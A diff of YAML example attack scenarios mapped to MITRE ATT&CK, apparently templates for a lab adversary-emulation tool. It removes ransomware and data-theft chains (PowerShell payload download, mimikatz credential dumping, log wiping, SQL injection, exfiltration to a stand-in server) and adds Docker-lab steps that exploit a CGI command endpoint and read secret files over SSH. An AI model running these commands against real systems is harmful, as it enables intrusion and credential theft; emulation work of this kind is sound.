@@ -1,135 +1,74 @@
-# Example 1: Ransomware Attack
 example_1: |
   {
-    "scenario_name": "Corporate Network Ransomware Attack",
-    "description": "Ransomware infection via phishing and data encryption for financial extortion",
+    "scenario_name": "Lab Discovery via Public-Facing App",
+    "description": "Attacker probes the victim container and validates command execution through the lab CGI endpoint.",
     "steps": [
       {
-        "description": "Send phishing emails with malicious attachments to employees. Disguise the malicious document as an invoice or contract to entice users to click and open it.",
-        "technique": "T1566.001 - Phishing: Spearphishing Attachment",
+        "description": "Use the vulnerable CGI endpoint to verify remote command execution from the attacker container.",
+        "technique": "T1190 - Exploit Public-Facing Application",
         "parameters": {
-          "filename": "Invoice_2024_Q4.docx",
-          "target": "finance department",
-          "email_subject": "Urgent: Outstanding Payment"
+          "command": "curl -fsS 'http://{{VICTIM_IP}}/cgi-bin/cmd.sh?cmd=id'",
+          "target": "attacker",
+          "execution_mode": "docker",
+          "expected_output": "uid="
         }
       },
       {
-        "description": "When the attachment is executed, a PowerShell script runs to download and execute the malicious payload from a remote server.",
-        "technique": "T1059.001 - Command and Scripting Interpreter: PowerShell",
+        "description": "Collect basic operating system details from the victim to confirm the target environment.",
+        "technique": "T1082 - System Information Discovery",
         "parameters": {
-          "command": "powershell.exe -ExecutionPolicy Bypass -File payload.ps1",
-          "payload_url": "https://malicious.com/stage2.exe"
+          "command": "curl -fsS 'http://{{VICTIM_IP}}/cgi-bin/cmd.sh?cmd=uname+-a'",
+          "target": "attacker",
+          "execution_mode": "docker",
+          "expected_output": "Linux"
         }
       },
       {
-        "description": "Create a registry Run key to maintain persistence across system reboots and ensure the malware continues to run.",
-        "technique": "T1547.001 - Boot or Logon Autostart Execution: Registry Run Keys",
-        "parameters": {
-          "registry_key": "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run",
-          "value_name": "WindowsUpdate",
-          "value_data": "C:\\Temp\\svchost.exe"
-        }
-      },
-      {
-        "description": "Inject code into high-privileged processes to gain administrator rights and elevate privileges for further malicious activities.",
-        "technique": "T1055 - Process Injection",
-        "parameters": {
-          "target_process": "explorer.exe",
-          "injection_method": "DLL injection"
-        }
-      },
-      {
-        "description": "Delete event logs and command history to prevent system recovery and hinder forensic investigation efforts.",
-        "technique": "T1070.004 - Indicator Removal: File Deletion",
-        "parameters": {
-          "delete_logs": "wevtutil cl System",
-          "clear_history": "Clear-History"
-        }
-      },
-      {
-        "description": "Scan network shares and local drives to identify target files for encryption based on file extensions.",
+        "description": "Enumerate the confidential directory exposed in the lab so later data collection can be verified.",
         "technique": "T1083 - File and Directory Discovery",
         "parameters": {
-          "scan_paths": ["C:\\Users", "\\\\fileserver\\shares"],
-          "target_extensions": ".docx,.xlsx,.pdf,.jpg"
-        }
-      },
-      {
-        "description": "Encrypt the identified files and display a ransom note demanding payment in cryptocurrency.",
-        "technique": "T1486 - Data Encrypted for Impact",
-        "parameters": {
-          "encryption": "AES-256",
-          "ransom_amount": "5 BTC",
-          "ransom_note": "README_DECRYPT.txt"
+          "command": "curl -fsS 'http://{{VICTIM_IP}}/cgi-bin/cmd.sh?cmd=ls+/home/victim/confidential'",
+          "target": "attacker",
+          "execution_mode": "docker",
+          "expected_output": "secrets.txt"
         }
       }
     ]
   }
 
-# Example 2: Data Exfiltration
 example_2: |
   {
-    "scenario_name": "Intellectual Property Theft Operation",
-    "description": "Intrusion via web application vulnerability followed by sensitive corporate data exfiltration",
+    "scenario_name": "Lab Recon and Credentialed Collection",
+    "description": "Attacker performs safe reconnaissance and then reads a known confidential file over SSH in the isolated lab.",
     "steps": [
       {
-        "description": "Exploit SQL injection vulnerability in a public-facing web application to gain initial access to the target system.",
-        "technique": "T1190 - Exploit Public-Facing Application",
+        "description": "Scan the victim host from the attacker container and verify that the exposed services are reachable.",
+        "technique": "T1046 - Network Service Scanning",
         "parameters": {
-          "vulnerability": "SQL Injection",
-          "target_url": "https://company.com/api/search",
-          "payload": "' OR '1'='1"
+          "command": "nmap -sT -p 22,80 --open {{VICTIM_IP}}",
+          "target": "attacker",
+          "execution_mode": "docker",
+          "expected_output": "22/tcp open"
         }
       },
       {
-        "description": "Upload a web shell to establish remote command execution capability and maintain access to the compromised server.",
-        "technique": "T1059.003 - Command and Scripting Interpreter: Windows Command Shell",
+        "description": "Authenticate to the victim with the lab credential and confirm the remote user context.",
+        "technique": "T1005 - Data from Local System",
         "parameters": {
-          "webshell_path": "/uploads/shell.php",
-          "initial_command": "whoami && ipconfig"
+          "command": "sshpass -p '{{VICTIM_PASSWORD}}' ssh -o StrictHostKeyChecking=no {{VICTIM_USER}}@{{VICTIM_IP}} 'cat /home/victim/confidential/secrets.txt'",
+          "target": "attacker",
+          "execution_mode": "docker",
+          "expected_output": "SECRET_API_KEY"
         }
       },
       {
-        "description": "Create a scheduled task for persistent access to ensure continued control even after system restarts.",
-        "technique": "T1053.005 - Scheduled Task/Job: Scheduled Task",
-        "parameters": {
-          "task_name": "WindowsUpdateCheck",
-          "command": "C:\\Temp\\backdoor.exe",
-          "trigger": "daily at 3:00 AM"
-        }
-      },
-      {
-        "description": "Dump credentials from LSASS memory to obtain additional user account information for lateral movement.",
-        "technique": "T1003.001 - OS Credential Dumping: LSASS Memory",
-        "parameters": {
-          "tool": "mimikatz",
-          "command": "sekurlsa::logonpasswords"
-        }
-      },
-      {
-        "description": "Scan network shares to identify locations containing sensitive data such as research or financial documents.",
-        "technique": "T1135 - Network Share Discovery",
-        "parameters": {
-          "scan_command": "net view /all",
-          "target_shares": ["\\\\fileserver\\research", "\\\\fileserver\\finance"]
-        }
-      },
-      {
-        "description": "Compress the collected data into a single archive file with password protection to prepare for exfiltration.",
+        "description": "Archive small pieces of victim host data through the CGI entry point to validate collection workflow.",
         "technique": "T1560.001 - Archive Collected Data: Archive via Utility",
         "parameters": {
-          "compression_tool": "7zip",
-          "output_file": "data.7z",
-          "password": "P@ssw0rd123"
-        }
-      },
-      {
-        "description": "Exfiltrate the encrypted data to an external server via the C2 channel using SSL/TLS encryption.",
-        "technique": "T1041 - Exfiltration Over C2 Channel",
-        "parameters": {
-          "c2_server": "https://exfil-server.com/upload",
-          "encryption": "SSL/TLS",
-          "chunk_size": "10MB"
+          "command": "curl -fsS 'http://{{VICTIM_IP}}/cgi-bin/cmd.sh?cmd=tar+czf+/tmp/loot.tgz+/etc/hostname+/etc/os-release+&&+echo+ARCHIVED'",
+          "target": "attacker",
+          "execution_mode": "docker",
+          "expected_output": "ARCHIVED"
         }
       }
     ]
